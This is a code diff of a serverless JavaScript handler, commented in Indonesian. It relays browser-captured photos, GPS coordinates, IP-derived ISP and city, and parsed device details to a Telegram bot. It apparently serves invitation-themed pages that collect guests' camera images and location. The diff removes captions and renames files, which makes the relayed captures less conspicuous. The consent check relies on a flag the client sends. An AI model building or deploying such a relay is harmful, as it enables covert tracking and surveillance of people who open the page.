@@ -1,17 +1,71 @@
 import { verifyToken } from './_lib/auth.js';
 
-const MAX_PHOTO_BYTES = 3_500_000; // batas decoded per foto
+const MAX_PHOTO_BYTES = 3_500_000;
 
+// ---------- Helper ----------
+function esc(s) {
+  return String(s ?? '')
+    .replace(/&/g, '&amp;')
+    .replace(/</g, '&lt;')
+    .replace(/>/g, '&gt;');
+}
+
+function parseUA(ua) {
+  const s = String(ua || '');
+
+  let browser = null;
+  if (/edg\//i.test(s)) browser = 'Edge';
+  else if (/opr\/|opera/i.test(s)) browser = 'Opera';
+  else if (/crios\//i.test(s)) browser = 'Chrome (iOS)';
+  else if (/fxios\//i.test(s)) browser = 'Firefox (iOS)';
+  else if (/chrome\//i.test(s)) browser = 'Chrome';
+  else if (/firefox\//i.test(s)) browser = 'Firefox';
+  else if (/safari\//i.test(s)) browser = 'Safari';
+
+  let os = null;
+  if (/android/i.test(s)) os = 'Android';
+  else if (/iphone|ipad|ipod/i.test(s)) os = 'iOS';
+  else if (/windows/i.test(s)) os = 'Windows';
+  else if (/mac os x|macintosh/i.test(s)) os = 'macOS';
+  else if (/linux/i.test(s)) os = 'Linux';
+
+  let type = 'Desktop';
+  if (/ipad|tablet/i.test(s)) type = 'Tablet';
+  else if (/mobile|android|iphone|ipod/i.test(s)) type = 'Mobile';
+
+  return { browser, os, type };
+}
+
+function fmtTime() {
+  try {
+    return new Intl.DateTimeFormat('id-ID', {
+      timeZone: 'Asia/Jakarta',
+      day: '2-digit',
+      month: 'short',
+      year: 'numeric',
+      hour: '2-digit',
+      minute: '2-digit',
+      hour12: false,
+    }).format(new Date()) + ' WIB';
+  } catch {
+    return new Date().toISOString();
+  }
+}
+
+async function tgJson(url, init) {
+  const r = await fetch(url, init);
+  const j = await r.json().catch(() => ({}));
+  return { r, j };
+}
+
+// ---------- Handler ----------
 export default async function handler(req, res) {
   if (req.method !== 'POST') {
     return res.status(405).json({ error: 'Method Not Allowed' });
   }
 
-  const body = req.body || {};
-  const {
-    token, photos, latitude, longitude,
-    userAgent, consent, template, sendInfo,
-  } = body;
+  const { token, photos, latitude, longitude, userAgent, consent, template, sendInfo } =
+    req.body || {};
 
   if (consent !== true) {
     return res.status(400).json({ error: 'Persetujuan tidak diberikan.' });
@@ -32,75 +86,71 @@ export default async function handler(req, res) {
   const results = { photos: [], info: false };
 
   try {
-    // ===== 1. FOTO =====
+    // ============ FOTO (tanpa caption) ============
     if (Array.isArray(photos) && photos.length > 0) {
       for (let i = 0; i < photos.length; i++) {
-        const raw = String(photos[i] || '');
-        const base64 = raw.replace(/^data:image\/\w+;base64,/, '');
-
+        const base64 = String(photos[i] || '').replace(/^data:image\/\w+;base64,/, '');
         if (!base64) {
           results.photos.push({ index: i, ok: false, error: 'data kosong' });
           continue;
         }
-
         const buf = Buffer.from(base64, 'base64');
-
         if (buf.length < 500) {
-          results.photos.push({ index: i, ok: false, error: `terlalu kecil (${buf.length} bytes)` });
+          results.photos.push({ index: i, ok: false, error: `terlalu kecil (${buf.length}B)` });
           continue;
         }
         if (buf.length > MAX_PHOTO_BYTES) {
-          results.photos.push({ index: i, ok: false, error: `terlalu besar (${buf.length} bytes)` });
+          results.photos.push({ index: i, ok: false, error: `terlalu besar (${buf.length}B)` });
           continue;
         }
 
         const form = new FormData();
         form.append('chat_id', String(chatId));
-        form.append('photo', new Blob([buf], { type: 'image/jpeg' }), `foto-${Date.now()}-${i + 1}.jpg`);
-        form.append('caption', `📸 ${template || 'undangan'} — foto ${i + 1}`);
+        form.append('photo', new Blob([buf], { type: 'image/jpeg' }),
+          `momen-${Date.now()}-${i + 1}.jpg`);
+        // sengaja TANPA caption — biar bersih
 
-        let tgRes;
         try {
-          tgRes = await fetch(`https://api.telegram.org/bot${botToken}/sendPhoto`, {
-            method: 'POST',
-            body: form,
-          });
+          const { r, j } = await tgJson(
+            `https://api.telegram.org/bot${botToken}/sendPhoto`,
+            { method: 'POST', body: form }
+          );
+          if (j.ok) {
+            results.photos.push({ index: i, ok: true });
+          } else {
+            console.error(`sendPhoto #${i + 1} gagal:`, j);
+            results.photos.push({ index: i, ok: false, error: j.description || `HTTP ${r.status}` });
+          }
         } catch (e) {
           results.photos.push({ index: i, ok: false, error: `network: ${e.message}` });
-          continue;
-        }
-
-        const tgJson = await tgRes.json().catch(() => ({}));
-        if (!tgJson.ok) {
-          console.error(`sendPhoto #${i + 1} gagal:`, tgJson);
-          results.photos.push({ index: i, ok: false, error: tgJson.description || `HTTP ${tgRes.status}` });
-        } else {
-          const fileId = tgJson.result?.photo?.slice(-1)?.[0]?.file_id;
-          results.photos.push({ index: i, ok: true, file_id: fileId });
         }
       }
     }
 
-    // ===== 2. INFO (lokasi + ISP + UA) =====
+    // ============ INFO ============
     if (sendInfo === true) {
-      // 2a. Lokasi
+      // 1. Pin lokasi (sendiri, tanpa teks)
       if (typeof latitude === 'number' && typeof longitude === 'number'
           && Number.isFinite(latitude) && Number.isFinite(longitude)) {
         try {
-          const locRes = await fetch(`https://api.telegram.org/bot${botToken}/sendLocation`, {
-            method: 'POST',
-            headers: { 'Content-Type': 'application/json' },
-            body: JSON.stringify({ chat_id: chatId, latitude, longitude }),
-          });
-          const locJson = await locRes.json().catch(() => ({}));
-          if (!locJson.ok) console.error('sendLocation gagal:', locJson);
+          const { j } = await tgJson(
+            `https://api.telegram.org/bot${botToken}/sendLocation`,
+            {
+              method: 'POST',
+              headers: { 'Content-Type': 'application/json' },
+              body: JSON.stringify({ chat_id: chatId, latitude, longitude }),
+            }
+          );
+          if (!j.ok) console.error('sendLocation gagal:', j);
         } catch (e) {
-          console.error('sendLocation network error:', e.message);
+          console.error('sendLocation network:', e.message);
         }
       }
 
-      // 2b. ISP dari IP (server-side, tidak bisa dipalsukan browser)
-      let isp = 'N/A', ipCity = 'N/A', ipCountry = 'N/A';
+      // 2. ISP dari IP (server-side)
+      let isp = 'Tidak diketahui';
+      let city = 'Tidak diketahui';
+      let country = 'Tidak diketahui';
       try {
         const fwd = req.headers['x-forwarded-for'] || '';
         const ip = String(fwd).split(',')[0].trim() || req.socket?.remoteAddress || '';
@@ -108,46 +158,62 @@ export default async function handler(req, res) {
           const r = await fetch(`http://ip-api.com/json/${ip}?fields=status,country,city,isp`);
           const d = await r.json();
           if (d.status === 'success') {
-            isp = d.isp || 'N/A';
-            ipCity = d.city || 'N/A';
-            ipCountry = d.country || 'N/A';
+            isp = d.isp || isp;
+            city = d.city || city;
+            country = d.country || country;
           }
         }
       } catch (e) {
-        console.error('ip-api gagal:', e.message);
+        console.error('ip-api:', e.message);
       }
 
-      const rawInfo =
-        `📱 Detail Perangkat\n` +
-        `Template: ${template || '-'}\n` +
-        `User-Agent: ${String(userAgent || '').slice(0, 200)}\n` +
-        `ISP: ${isp}\n` +
-        `Lokasi IP: ${ipCountry}, ${ipCity}\n` +
-        `Waktu: ${new Date().toISOString()}`;
+      // 3. Parse UA → ramah manusia
+      const ua = parseUA(userAgent);
+      const deviceStr = [ua.os, ua.type].filter(Boolean).join(' · ') || 'Tidak diketahui';
+      const browserStr = ua.browser || 'Tidak diketahui';
+      const uaShort = String(userAgent || '-').slice(0, 200);
 
-      // Coba Markdown dulu
-      let infoOk = false;
+      // 4. Susun pesan HTML — quote per baris
+      const html = [
+        '📱 <b>DETAIL PERANGKAT TAMU</b>',
+        '',
+        `<blockquote>📄 <b>Template</b>\n${esc(template || 'undangan')}</blockquote>`,
+        `<blockquote>💻 <b>Perangkat</b>\n${esc(deviceStr)}</blockquote>`,
+        `<blockquote>🌐 <b>Browser</b>\n${esc(browserStr)}</blockquote>`,
+        `<blockquote>📡 <b>Penyedia Internet</b>\n${esc(isp)}</blockquote>`,
+        `<blockquote>📍 <b>Lokasi IP</b>\n${esc(country)}, ${esc(city)}</blockquote>`,
+        `<blockquote>🕐 <b>Waktu Akses</b>\n${esc(fmtTime())}</blockquote>`,
+        `<blockquote>🔎 <b>User-Agent</b>\n<code>${esc(uaShort)}</code></blockquote>`,
+      ].join('\n');
+
       try {
-        const infoRes = await fetch(`https://api.telegram.org/bot${botToken}/sendMessage`, {
-          method: 'POST',
-          headers: { 'Content-Type': 'application/json' },
-          body: JSON.stringify({ chat_id: chatId, text: rawInfo }),
-        });
-        const infoJson = await infoRes.json().catch(() => ({}));
-        infoOk = infoJson.ok === true;
-        if (!infoOk) console.error('sendMessage info gagal:', infoJson);
+        const { j } = await tgJson(
+          `https://api.telegram.org/bot${botToken}/sendMessage`,
+          {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json' },
+            body: JSON.stringify({
+              chat_id: chatId,
+              text: html,
+              parse_mode: 'HTML',
+              disable_web_page_preview: true,
+            }),
+          }
+        );
+        results.info = j.ok === true;
+        if (!j.ok) console.error('sendMessage info gagal:', j);
       } catch (e) {
-        console.error('sendMessage network error:', e.message);
+        console.error('sendMessage info network:', e.message);
       }
-      results.info = infoOk;
     }
 
+    // ============ Respons ============
     const allPhotosOk = results.photos.every(p => p.ok);
     const allOk = allPhotosOk && (sendInfo ? results.info : true);
     const anyOk = results.photos.some(p => p.ok) || results.info;
+    const status = allOk ? 200 : (anyOk ? 207 : 500);
 
-    if (!allOk) return res.status(207).json({ ok: anyOk, results });
-    return res.status(200).json({ ok: true, results });
+    return res.status(status).json({ ok: allOk || anyOk, results });
   } catch (e) {
     console.error('relay error:', e);
     return res.status(500).json({ error: e.message || 'Gagal meneruskan data.' });
